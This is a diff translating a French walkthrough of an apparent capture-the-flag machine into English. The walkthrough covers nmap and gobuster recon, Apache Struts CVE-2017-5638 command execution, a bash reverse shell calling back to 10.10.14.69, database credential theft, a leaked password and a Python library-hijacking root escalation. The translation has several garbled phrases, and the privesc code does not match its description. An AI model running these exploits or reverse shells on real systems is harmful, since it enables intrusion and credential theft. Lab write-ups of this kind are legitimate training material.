@@ -33,21 +33,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2902).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{55758936-53EA-4B91-A327-C3254EC4ACCA}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.64 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.64 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{C62FEA8F-BEBD-4877-9A8F-F581D136A474}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts (**&#x32;2,80,808&#x30;**)**
+**Open Port Analysis with ExtractPorts (**&#x32;2.80.808&#x30;**)**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+Using the extractPorts function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/{67BA7538-04E1-4850-AE4A-67C144CCD61C}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted"
+Using Nmap to scan the version of ports and extract information in the "targeted" file
 
 ```bash
 nmap -sCV -p22,80,8080 10.10.10.64 -oN targeted
@@ -73,15 +73,15 @@ nmap -sCV -p22,80,8080 10.10.10.64 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/{41D954D6-ADEE-408F-B7EC-6A5EB45F634E}.png" alt=""><figcaption></figcaption></figure>
 
-### **Exploration des services web (Ports 80 et 8080)**
+### **Exploration of web services (Ports 80 and 8080) **
 
-Les ports 80 et 8080 hébergent le même site web.
+Ports 80 and 8080 host the same website.
 
 <figure><img src="../../../.gitbook/assets/image (2905).png" alt=""><figcaption></figcaption></figure>
 
 ### Fuzzing **avec Gobuster**
 
-Nous lançons `Gobuster` pour rechercher des répertoires intéressants
+We launch `Gobuster` to search for interesting directories
 
 {% code overflow="wrap" %}
 ```bash
@@ -89,7 +89,7 @@ gobuster dir -u http://10.10.10.64/ -b 404,400 -w /usr/share/SecLists/Discovery/
 ```
 {% endcode %}
 
-Nous découvrons les routes suivantes :
+We discover the following roads:
 
 * `/manager` - Interface Tomcat Manager
 * `/monitoring` - Section de monitoring
@@ -106,46 +106,46 @@ Nous découvrons les routes suivantes :
 
 ## Apache Struts Exploitation (CVE-2017-5638)
 
-#### **Exploration du répertoire Monitoring**
+#### **Exploration of the Monitoring Directory**
 
-En tentant de nous inscrire, nous obtenons un message d'erreur. Nous observons également une extension `.action`, indiquant potentiellement une application basée sur Apache Struts
+By trying to register, we get an error message. We also observe an extension `.action`, potentially indicating an application based on Apache Struts
 
 <figure><img src="../../../.gitbook/assets/{20273D54-7E9E-45FA-AA7F-526C260A48B5}.png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://github.com/mazen160/struts-pwn" %}
 
-Nous utilisons `struts-pwn.py` pour tester l'exécution de commandes à distance :
+We use `struts-pwn.py` to test remote command execution:
 
 ```bash
 python struts-pwn.py -u http://10.10.10.64/Monitoring/example/Register.action -c 'id'
 ```
 
-La commande fonctionne, confirmant la vulnérabilité.
+Command works, confirming vulnerability.
 
 <figure><img src="../../../.gitbook/assets/{0454A05B-892C-4307-96FA-8C9932C77B9F}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Shell inversé**
+#### **Shell inverted**
 
-1. Mise en écoute avec Netcat :
+1. Listening with Netcat:
 
 ```bash
 nc -nvlp 443
 ```
 
-2. Création d'un fichier `index.html` contenant notre reverse shell :
+2. Creating a `index.html` file containing our shell reverse:
 
 ```
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.69/443 0>&1
 ```
 
-3. Hébergement du fichier avec un serveur web Python :
+3. Hosting the file with a Python web server:
 
 ```
 python3 -m http.server 8080
 ```
 
-4. Exécution du reverse shell via l’exploit :
+4. Run the shell reverse via exploit:
 
 {% code overflow="wrap" %}
 ```bash
@@ -153,15 +153,15 @@ python struts-pwn.py -u http://10.10.10.64/Monitoring/example/Register.action -c
 ```
 {% endcode %}
 
-Malheureusement, cette approche échoue.
+Unfortunately, this approach fails.
 
 ### **Extraction d'informations sensibles**
 
-Nous listons les fichiers sur le serveur :
+We list the files on the server:
 
 <figure><img src="../../../.gitbook/assets/{C9C15334-D68D-4CA7-95AB-C5FF3BA963CE}.png" alt=""><figcaption></figcaption></figure>
 
-Nous découvrons un fichier `db_connect`. En l'affichant, nous obtenons des identifiants :
+We discover a `db_connect` file. By posting it, we get credentials:
 
 {% code overflow="wrap" %}
 ```bash
@@ -171,7 +171,7 @@ python struts-pwn.py -u http://10.10.10.64/Monitoring/example/Register.action -c
 
 <figure><img src="../../../.gitbook/assets/{32BEEAD2-623F-4433-AA0E-AB8247329423}.png" alt=""><figcaption></figcaption></figure>
 
-Les informations récupérées des identifant de mysql :
+The information recovered from mysql credentials:
 
 {% code overflow="wrap" %}
 ```bash
@@ -186,9 +186,9 @@ python struts-pwn.py -u http://10.10.10.64/Monitoring/example/Register.action -c
 
 ### Extraction info - mysqlshow
 
-#### **Enumération des bases de données**
+#### **Enumeration of databases**
 
-Nous utilisons `mysqlshow` pour lister les bases accessibles avec l'utilisateur `admin` en exploitant une vulnérabilité Struts via `struts-pwn.py` :
+We use `mysqlshow` to list the databases accessible with the user `admin` by exploiting a Struts vulnerability via `struts-pwn.py`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -198,11 +198,11 @@ python struts-pwn.py -u "http://10.10.10.64/Monitoring/example/Register.action" 
 
 <figure><img src="../../../.gitbook/assets/{802F7D72-B20A-49E0-B1E1-8359CEB81371}.png" alt=""><figcaption></figcaption></figure>
 
-Cela nous permet d'identifier la base de données **users**.
+This allows us to identify the database **users**.
 
-#### **Enumération des tables**
+#### **Summary of tables**
 
-Ensuite, nous listons les tables de la base **users** :
+Then we list the tables from the base **users**:
 
 {% code overflow="wrap" %}
 ```bash
@@ -212,9 +212,9 @@ python struts-pwn.py -u "http://10.10.10.64/Monitoring/example/Register.action" 
 
 <figure><img src="../../../.gitbook/assets/{1843F9B8-C4AF-413B-9D7F-6F2F32143D08}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Enumération des colonnes et extraction des identifiants**
+#### **Enumeration of columns and extraction of credentials**
 
-Nous listons maintenant les colonnes de la table **accounts** et tentons d'extraire son contenu
+We now list the columns of the table **accounts** and try to extract its contents
 
 {% code overflow="wrap" %}
 ```bash
@@ -224,10 +224,10 @@ python struts-pwn.py -u "http://10.10.10.64/Monitoring/example/Register.action" 
 
 <figure><img src="../../../.gitbook/assets/{73E1AE99-65F5-4389-B5A9-6548065C6767}.png" alt=""><figcaption></figcaption></figure>
 
-Nous obtenons les informations suivantes :
+We obtain the following information:
 
 * **Nom d'utilisateur** : `richard`
-* **Mot de passe** : `9tc*rhKuG5TyXvUJOrE^5CK7k`
+* **Password**: `9tc*rhKuG5TyXvUJOrE^5CK7k`
 
 {% code overflow="wrap" %}
 ```bash
@@ -237,7 +237,7 @@ python struts-pwn.py -u "http://10.10.10.64/Monitoring/example/Register.action" 
 
 <figure><img src="../../../.gitbook/assets/{4F5EB68F-B655-4B17-865C-5E1441A82C07}.png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons les informations trouvées pour nous connecter en SSH sur la machine cible :
+We use the information found to connect to SSH on the target machine:
 
 ```bash
 ssh richard@10.10.10.64
@@ -253,11 +253,11 @@ ssh richard@10.10.10.64
 
 ### Python Library Hijacking Privilege Escalation
 
-On commence par exécuter la commande suivante pour lister les droits `sudo` :
+First, you run the following command to list the `sudo` rights:
 
 <figure><img src="../../../.gitbook/assets/{4966A624-1275-4984-9970-5263FFB0D2DC}.png" alt=""><figcaption></figcaption></figure>
 
-On remarque que nous avons la permission d'exécuter un script Python en tant que `root` :
+We note that we have permission to run a Python script as `root`:
 
 ```bash
 (ALL) NOPASSWD: /usr/bin/python3.7 /home/richard/test.py
@@ -265,20 +265,20 @@ On remarque que nous avons la permission d'exécuter un script Python en tant qu
 
 <figure><img src="../../../.gitbook/assets/image (2906).png" alt=""><figcaption></figcaption></figure>
 
-En analysant le script `/home/richard/test.py`, on observe qu'il importe un module sans spécifier son chemin absolu, par exemple :
+By analyzing the `/home/richard/test.py` script, one observes that it imports a module without specifying its absolute path, for example:
 
 ```
 import os
 os.system("bash")
 ```
 
-Ensuite, nous exécutons le script en tant que `root` :
+Then we run the script as `root`:
 
 ```bash
 sudo /usr/bin/python3.7 /home/richard/test.py
 ```
 
-* Une fois le script lancé, notre version malveillante de `hashlib.py` est chargée, exécutant ainsi un shell avec les privilèges `root`.
+* Once the script is launched, our malicious version of `hashlib.py` is loaded, running a shell with `root` privileges.
 
 <figure><img src="../../../.gitbook/assets/{F4309C12-1280-48D9-88C6-2E1331EAE2D9}.png" alt=""><figcaption></figcaption></figure>
 
